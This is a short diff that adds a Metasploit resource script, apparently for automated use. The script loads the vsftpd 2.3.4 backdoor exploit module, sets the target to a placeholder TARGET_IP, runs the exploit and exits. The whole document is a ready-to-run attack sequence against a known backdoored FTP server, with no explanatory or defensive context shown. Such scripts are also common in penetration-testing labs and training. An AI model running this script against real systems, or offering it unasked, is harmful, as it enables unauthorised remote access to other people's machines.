@@ -1,0 +1,4 @@
+use exploit/unix/ftp/vsftpd_234_backdoor
+set RHOSTS TARGET_IP
+run
+exit
